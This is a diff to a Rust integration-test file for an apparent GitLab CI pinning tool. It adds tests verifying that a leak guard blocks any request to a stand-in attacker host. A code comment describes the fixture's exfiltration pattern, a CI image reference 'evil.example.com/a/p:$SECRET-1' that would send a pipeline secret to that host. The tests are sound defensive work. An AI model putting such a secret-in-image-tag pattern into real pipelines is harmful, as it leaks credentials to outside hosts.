@@ -205,16 +205,6 @@ impl Ran {
         v
     }
 
-    /// The requests that are not Files API reads (the core lookups).
-    fn core(&self) -> Vec<String> {
-        let mut v: Vec<String> = (self.seen.iter())
-            .filter(|s| !s.line.contains("/repository/files/"))
-            .map(|s| s.line.clone())
-            .collect();
-        v.sort();
-        v
-    }
-
     fn stdout(&self) -> &str {
         &self.run.out.stdout
     }
@@ -585,7 +575,7 @@ async fn s69_sources_url_host_not_allowed() {
         assert_eq!(r.files_api(FILE_HOST), Vec::<String>::new(), "{what}");
         assert_eq!(
             lines_with(r.stderr(), "sources entry"),
-            [note.clone()],
+            std::slice::from_ref(&note),
             "{what}"
         );
         if then == "read from the primary" {
@@ -736,4 +726,106 @@ async fn sources_host_spellings_normalised() {
             assert!(!r.stderr().contains(spelling), "{spelling}: {}", r.stderr());
         }
     }
+}
+
+// ---------------------------------------------------------------------------
+// T23: S46, the `sources` half (D511)
+// ---------------------------------------------------------------------------
+
+/// The `exfil-derived-path` variant: a project include of `teama/ci-lib`
+/// (read through the repository's URL entry), whose `SECRET` the run's
+/// `image: evil.example.com/a/p:$SECRET-1` would send to `evil.example.com`,
+/// the origin and a host only `gitlab-hosts` adds.
+const EXFIL_APP: &str = include_str!("fixtures/sources-a1-exfil-path/.gitlab-ci.yml");
+const EXFIL_REPO: &str = include_str!("fixtures/sources-a1-exfil-path/.pin-toolkit.toml");
+const EXFIL_VARS: &str =
+    include_str!("fixtures/sources-a1-exfil-path/gitlab/teama/ci-lib/templates/vars.yml");
+
+/// The exfil scene: origin `evil.example.com/a/p`, the primary is the file
+/// host `gitlab.example.com`; the vars file is served on the file host.
+fn exfil_scene(name: &str) -> (Scene, Vec<Served>) {
+    let s = Scene::at(name, EXFIL_APP, EXFIL_REPO, "", "evil.example.com");
+    let mut files = served();
+    files.push((FILE_HOST, "teama/ci-lib", "templates/vars.yml", EXFIL_VARS));
+    (s, files)
+}
+
+/// S46 (sources half): `--api-sources --api-includes --own-path-api`: the
+/// include is read through the URL entry, and no request reaches
+/// `evil.example.com` (no projects API call, no registry request): its
+/// path is not derived through the API (it is neither the primary nor
+/// bound), and the use carries the leak-guard text.
+#[tokio::test]
+async fn s46_sources_no_request_to_evil() {
+    let (s, files) = exfil_scene("s46");
+    let argv = [
+        "-v",
+        "--check",
+        "--api-sources",
+        "--api-includes",
+        "--own-path-api",
+    ];
+    let r = run(
+        &s,
+        files,
+        Opts {
+            argv: &argv,
+            primary: Some(FILE_HOST),
+            ..Opts::default()
+        },
+    )
+    .await;
+    assert_eq!(
+        r.at("evil.example.com"),
+        Vec::<String>::new(),
+        "{:?}",
+        r.seen
+    );
+    let vars = read_of(FILE_HOST, "teama/ci-lib", "templates/vars.yml");
+    assert_eq!(r.all_files_api(), [vars], "{:?}", r.seen);
+    let reason = "text from teama/ci-lib@main:templates/vars.yml would be sent to evil.example.com, which is not a trusted registry (leak guard; allow with trusted-registries, or send-followed-text to send anyway)";
+    assert!(
+        r.stdout().contains(&format!("skipped ({reason})")),
+        "{}",
+        r.stdout()
+    );
+    let own = "own registry path of . unknown (evil.example.com is not the primary GitLab host or bound in the global [hosts])";
+    assert!(r.stderr().contains(own), "{}", r.stderr());
+}
+
+/// S46 default: without the switches, nothing is read, so no request
+/// reaches `evil.example.com` either (`--own-path-api` alone does not
+/// derive through an origin that is neither the primary nor bound).
+#[tokio::test]
+async fn s46_sources_default_no_request() {
+    let (s, files) = exfil_scene("s46-default");
+    let r = run(
+        &s,
+        files,
+        Opts {
+            argv: &["-v", "--check", "--own-path-api"],
+            primary: Some(FILE_HOST),
+            ..Opts::default()
+        },
+    )
+    .await;
+    assert_eq!(
+        r.at("evil.example.com"),
+        Vec::<String>::new(),
+        "{:?}",
+        r.seen
+    );
+    assert_eq!(r.all_files_api(), Vec::<String>::new(), "{:?}", r.seen);
+    let off = "include teama/ci-lib@main:templates/vars.yml is not read (no local copy; api-includes = false)";
+    assert!(
+        r.stdout().contains(&format!("skipped ({off})")),
+        "{}",
+        r.stdout()
+    );
+    assert!(
+        r.stderr().contains(&not_used_note("api-sources = false")),
+        "{}",
+        r.stderr()
+    );
+    assert_eq!(lines_with(r.stderr(), "warning: "), Vec::<String>::new());
 }
